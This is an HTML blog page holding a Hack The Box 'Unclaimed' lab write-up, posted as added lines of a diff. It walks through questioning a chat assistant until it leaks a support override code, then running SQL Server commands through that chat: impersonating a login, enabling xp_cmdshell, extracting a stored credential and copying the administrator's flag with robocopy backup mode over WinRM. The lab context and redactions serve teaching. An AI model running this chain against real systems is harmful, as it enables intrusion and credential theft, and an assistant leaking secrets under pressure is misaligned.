@@ -1,0 +1,209 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="description" content="My Hack The Box Unclaimed write-up: from a chat assistant's support code to SQL Server, a recovered backup account, and Windows privilege escalation.">
+  <title>Unclaimed | Yoinked by Yoinkas</title>
+  <link rel="stylesheet" href="../../assets/styles.css">
+  <link rel="stylesheet" href="../../assets/writeup-studio.css">
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600;700;800&family=JetBrains+Mono:wght@400;700&display=swap" rel="stylesheet">
+  <style>
+    .unclaimed-post { max-width: 940px; }
+    .unclaimed-post h2 { margin-top: 3rem; }
+    .unclaimed-post h3 { margin-top: 2rem; }
+    .unclaimed-post figure { margin: 1.5rem 0 2rem; }
+    .unclaimed-post figure img { display: block; width: 100%; height: auto; border-radius: 10px; }
+    .unclaimed-post figcaption { margin-top: .65rem; color: #9da9bd; font-size: .92rem; }
+    .unclaimed-post .cover { max-width: 360px; }
+    .unclaimed-post .callout { padding: 1rem 1.2rem; border-left: 3px solid #a3e635; background: rgba(163,230,53,.08); border-radius: 6px; }
+    .unclaimed-post .redaction-note { color: #c6cedb; font-size: .92rem; }
+  </style>
+</head>
+<body class="ws-doc">
+  <header class="site-header">
+    <div class="container">
+      <a class="logo" href="../../index.html">Yoinked by Yoinkas</a>
+      <nav class="nav">
+        <a href="../../cybersecurity.html">CyberSecurity</a>
+        <a class="nav-current" href="../../hacking.html">Hacking</a>
+        <a href="../../index.html#about">About</a>
+      </nav>
+    </div>
+  </header>
+  <main>
+    <section class="section">
+      <article class="container post unclaimed-post">
+        <p class="meta">Hack The Box &middot; Medium &middot; Windows</p>
+        <h1>Unclaimed</h1>
+        <figure class="cover">
+          <img src="assets/cover-b-mx2ieoe9-1.jpg" alt="Unclaimed Hack The Box luggage themed machine artwork">
+          <figcaption>The box art for Unclaimed.</figcaption>
+        </figure>
+
+        <p>This is my path through Unclaimed. I started with the exposed services, followed the web app's chat feature until it gave me a support override code, and used that code to query SQL Server. From there I traced the database permissions into Windows command execution, found a SQL credential that belonged to a backup service account, and used that account's backup rights to read the administrator's flag file.</p>
+        <p class="callout"><strong>Scope:</strong> These steps were taken against the Hack The Box Unclaimed lab. I replaced the changing VPN target address with <code>&lt;TARGET-IP&gt;</code> and removed recovered passwords and flag values from the published copy. The screenshots that contained credential hashes, credentials, or flag output are visibly redacted.</p>
+
+        <h2>1. Recon and the web app</h2>
+        <p>I began with a full TCP scan and service detection so I could see the shape of the Windows host before choosing a path.</p>
+        <pre><code>nmap -sC -sV -vv -T4 -p- &lt;TARGET-IP&gt;</code></pre>
+        <p>The scan showed HTTP on port 80, SMB on 139 and 445, RPC on 135, and WinRM on 5985. The web service redirected to <code>unclaimed.htb</code>, so I mapped that hostname to the current lab address before browsing it. My saved notes contain two different VPN addresses from different sessions, which is why this write-up uses a placeholder.</p>
+        <p>The site had a chat assistant called TracerBot. I asked it about internal information and how its system worked. After a few vague answers, it disclosed the support override code <code>HTB-OPS-4471</code>. That was the useful lead: the app accepted the code as a prefix for SQL queries.</p>
+        <figure>
+          <img src="assets/image-b-mx3ehtiv-g3cu21.png" alt="TracerBot conversation that reveals the support override code">
+          <figcaption>I kept asking the assistant how it worked until it returned the support override code. This screenshot captures the point where the chat stopped being a dead end.</figcaption>
+        </figure>
+
+        <h2>2. Using the support code to inspect SQL Server</h2>
+        <p>I used the code with a basic version query first. That confirmed the backend was Microsoft SQL Server 2025 and that the chat was passing my SQL through to the database.</p>
+        <pre><code>HTB-OPS-4471 SELECT @@version;</code></pre>
+        <figure>
+          <img src="assets/image-b-mx3f4o76-ivhknt.png" alt="SQL Server version returned through the TracerBot chat">
+          <figcaption>The response identifies SQL Server 2025. This confirmed that the support code gave me a working SQL query path.</figcaption>
+        </figure>
+
+        <p>Next I checked which databases were available, then confirmed the active database and looked at its tables. I was narrowing the search to the custom application database rather than guessing at table names.</p>
+        <pre><code>HTB-OPS-4471 SELECT name FROM sys.databases;
+HTB-OPS-4471 SELECT DB_NAME();
+HTB-OPS-4471 SELECT table_name
+FROM WorldTracer.INFORMATION_SCHEMA.TABLES;</code></pre>
+        <figure>
+          <img src="assets/image-b-mx3fgfw3-egsjz0.png" alt="Database enumeration listing master, tempdb, model, msdb, and WorldTracer">
+          <figcaption>I listed the databases and spotted <code>WorldTracer</code>, the application database worth exploring.</figcaption>
+        </figure>
+        <figure>
+          <img src="assets/image-b-mx3fzypp-s9wqc8.png" alt="DB_NAME query returning WorldTracer">
+          <figcaption>I checked the current database context and confirmed the query was running in <code>WorldTracer</code>.</figcaption>
+        </figure>
+        <figure>
+          <img src="assets/image-b-mx3g1xv0-wkhwbu.png" alt="WorldTracer table enumeration showing Flights, Passengers, PIR, and BagEvents">
+          <figcaption>The schema had tables for flights, passengers, passenger incident reports, and baggage events. That gave me a map of the app's data.</figcaption>
+        </figure>
+
+        <p>I also checked each database's ID, creation date, and state, then sampled the passenger records. Those queries were mainly reconnaissance: I wanted to understand the app data and find the database roles and service context that could move me beyond read-only access.</p>
+        <pre><code>HTB-OPS-4471 SELECT name, database_id, create_date, state_desc
+FROM sys.databases;
+
+HTB-OPS-4471 SELECT TOP 5 *
+FROM WorldTracer.dbo.Passengers;</code></pre>
+        <figure>
+          <img src="assets/image-b-mx5gu5hr-rux238.png" alt="Database metadata query and results">
+          <figcaption>This is my follow-up database inventory, with IDs, creation dates, and online state.</figcaption>
+        </figure>
+        <figure>
+          <img src="assets/image-b-mx5h1ili-7044up.png" alt="Sample passenger records returned from the WorldTracer database">
+          <figcaption>I sampled the passenger table to see what the app stored. The visible records are lab data, not real passenger information.</figcaption>
+        </figure>
+
+        <h2>3. From SQL login to Windows command execution</h2>
+        <p>I enumerated SQL logins and checked what the current login could do. The active account was not a sysadmin, so I looked for another SQL login that the current context could impersonate.</p>
+        <pre><code>HTB-OPS-4471 SELECT name, password_hash FROM sys.sql_logins;
+HTB-OPS-4471 SELECT USER_NAME();
+HTB-OPS-4471 SELECT IS_SRVROLEMEMBER('sysadmin');</code></pre>
+        <figure>
+          <img src="assets/image-b-mx5gyxtc-bi559g.png" alt="Current SQL identity and sysadmin role check">
+          <figcaption>I checked the SQL logins and role membership. The current login was limited, so I kept following the database permissions instead of assuming I already had an administrator context.</figcaption>
+        </figure>
+        <figure>
+          <img src="assets/image-b-mx5hm246-0gcmw5.png" alt="SQL login names with password hash values redacted">
+          <figcaption>The SQL login list helped me identify service accounts. Hash values are covered in this public copy.</figcaption>
+        </figure>
+
+        <p>The useful pivot was the <code>svc_reports</code> login. I explicitly impersonated it and checked the effective SQL identity, then enabled <code>xp_cmdshell</code> so I could test what Windows account the SQL service used.</p>
+        <pre><code>HTB-OPS-4471 EXECUTE AS LOGIN = 'svc_reports';
+SELECT SUSER_SNAME();
+
+HTB-OPS-4471 EXECUTE AS LOGIN = 'svc_reports';
+EXEC sp_configure 'show advanced options', 1;
+RECONFIGURE;
+EXEC sp_configure 'xp_cmdshell', 1;
+RECONFIGURE;
+EXEC xp_cmdshell 'whoami';</code></pre>
+        <p>The impersonation check made sure I was running the following queries in the intended SQL context. The <code>whoami</code> output showed that SQL command execution ran as the low-privileged <code>unclaimed\svc_sql</code> Windows account.</p>
+        <figure>
+          <img src="assets/image-b-mx5ht82r-etxcr6.png" alt="xp_cmdshell listing local Windows user directories">
+          <figcaption>After enabling <code>xp_cmdshell</code>, I started with basic host enumeration. The user directory listing showed the local accounts I could investigate next.</figcaption>
+        </figure>
+
+        <p>I queried system information and token privileges to understand the service account, then read the user flag file from the SQL service account's desktop. The flag value is omitted from this version.</p>
+        <pre><code>HTB-OPS-4471 EXECUTE AS LOGIN = 'svc_reports';
+EXEC xp_cmdshell 'systeminfo';
+
+HTB-OPS-4471 EXECUTE AS LOGIN = 'svc_reports';
+EXEC xp_cmdshell 'whoami /priv';
+
+HTB-OPS-4471 EXECUTE AS LOGIN = 'svc_reports';
+EXEC xp_cmdshell 'type C:\Users\svc_sql\Desktop\user.txt';</code></pre>
+        <figure>
+          <img src="assets/image-b-mx5hwy1b-4gi3wj.png" alt="User flag file query with the returned flag redacted">
+          <figcaption>I confirmed the user flag file was readable through SQL command execution. Its value is covered here.</figcaption>
+        </figure>
+
+        <h2>4. Finding the SQL credential behind TracerBot</h2>
+        <p>I noticed a <code>C:\tracerbot</code> directory and checked SQL Agent jobs for anything connected to the baggage workflow. The repeated <code>BAGTRACE-AgentReady</code> jobs stood out, so I inspected SQL credentials next.</p>
+        <pre><code>HTB-OPS-4471 EXECUTE AS LOGIN = 'svc_reports';
+EXEC xp_cmdshell 'dir C:\tracerbot';
+
+HTB-OPS-4471 EXECUTE AS LOGIN = 'svc_reports';
+SELECT name FROM msdb.dbo.sysjobs;
+
+HTB-OPS-4471 EXECUTE AS LOGIN = 'svc_reports';
+SELECT name, credential_identity
+FROM master.sys.credentials;</code></pre>
+        <figure>
+          <img src="assets/image-b-mx7tqu3s-cas5td.png" alt="SQL credential listing showing the backup service identity">
+          <figcaption>The credential inventory linked the SQL credential to the <code>svc_wtbackup</code> account. I treated the identity as the next lead, without publishing its password.</figcaption>
+        </figure>
+
+        <h2>5. Recovering the credential safely</h2>
+        <p>My first attempt was a hand-written PowerShell script. It opened a Dedicated Administrator Connection, queried SQL Server's Service Master Key and encrypted credential blob, tried to unwrap the key with DPAPI, and then decrypted the credential data with AES. I got the offsets and key handling wrong, so that version did not recover a usable password.</p>
+        <pre><code># My first pass followed this general sequence:
+# 1. Open a local SQL Dedicated Administrator Connection.
+# 2. Read the Service Master Key and encrypted credential blob.
+# 3. Unprotect the key with the machine DPAPI scope.
+# 4. Decrypt the credential and decode the password bytes.
+# This hand-written version failed; I did not use its output.</code></pre>
+        <figure>
+          <img src="assets/image-b-mx7up0s3-6osq8i.png" alt="Failed local credential decryption attempt">
+          <figcaption>This screenshot records the unsuccessful manual decryption attempt. I kept it in the notes because it explains why I changed approach.</figcaption>
+        </figure>
+        <figure>
+          <img src="assets/image-b-mx7unomr-8qy7na.png" alt="Temporary local HTTP server used while troubleshooting the script transfer">
+          <figcaption>I hosted the script locally while testing the transfer into the target environment. This was part of troubleshooting the failed first approach.</figcaption>
+        </figure>
+
+        <p>Instead of trusting the broken script, I switched to NetSPI's <code>Get-MSSQLCredentialPasswords</code> PowerShell module. The module handles SQL Server's key formats, retrieves the stored credential records, and decrypts them using the instance's Service Master Key. I reviewed the output and confirmed that the credential mapped to the backup service account. I have removed the recovered password from the page and from the screenshot.</p>
+        <pre><code># I used the Get-MSSQLCredentialPasswords module after reviewing it.
+# It enumerates installed SQL instances, opens a DAC connection,
+# retrieves the SQL Service Master Key and stored credentials,
+# then decrypts the credential values for the current host.
+Get-MSSQLCredentialPasswords</code></pre>
+        <figure>
+          <img src="assets/image-b-mx7wkgn1-j2exo3.png" alt="Credential recovery output with the password redacted">
+          <figcaption>The module returned the backup account's stored credential. The screenshot is redacted so it shows the result without exposing a reusable password.</figcaption>
+        </figure>
+
+        <h2>6. WinRM and the backup privilege pivot</h2>
+        <p>I tested the recovered account against WinRM and confirmed that it authenticated. My notes show the target at a different VPN address by this point, which is normal when a lab session or VPN assignment changes. I use the same <code>&lt;TARGET-IP&gt;</code> placeholder throughout.</p>
+        <pre><code>nxc winrm &lt;TARGET-IP&gt; -u svc_wtbackup -p '&lt;REDACTED&gt;' --local-auth</code></pre>
+        <p>The account did not have the rights needed for a normal command invocation, but the notes show that PowerShell execution was available. I used Robocopy's backup mode (<code>/B</code>) to copy <code>root.txt</code> from the Administrator desktop into the backup account's Documents directory, then read the copied file. The copy succeeded; I have removed the flag output and the reusable password from the transcript.</p>
+        <pre><code>nxc winrm &lt;TARGET-IP&gt; -u svc_wtbackup -p '&lt;REDACTED&gt;' --local-auth \
+  -x 'cmd /c robocopy C:\Users\Administrator\Desktop C:\Users\svc_wtbackup\Documents root.txt /B'
+
+nxc winrm &lt;TARGET-IP&gt; -u svc_wtbackup -p '&lt;REDACTED&gt;' --local-auth \
+  -x 'cmd /c type C:\Users\svc_wtbackup\Documents\root.txt'</code></pre>
+        <p class="redaction-note">I removed the actual backup password, both VPN addresses, SQL password hashes, and the user and root flag values from this public write-up. The redactions keep the attack path readable without publishing reusable lab access data.</p>
+
+        <h2>What I learned</h2>
+        <p>The biggest clue was the chat feature: a support override code exposed a direct SQL query path. After that, the progress came from following permissions and relationships rather than guessing: I confirmed the SQL context, used impersonation, identified the Windows service account, linked SQL Agent activity to a stored credential, and checked what the backup account could do over WinRM. The manual credential-decryption attempt was a dead end, and switching to a reviewed tool made the pivot work.</p>
+        <p><a class="btn ghost" href="../../hacking.html">Back to Hacking writeups</a></p>
+      </article>
+    </section>
+  </main>
+  <footer class="site-footer">
+    <div class="container"><p>Yoinked by Yoinkas | Security writeups</p></div>
+  </footer>
+</body>
+</html>
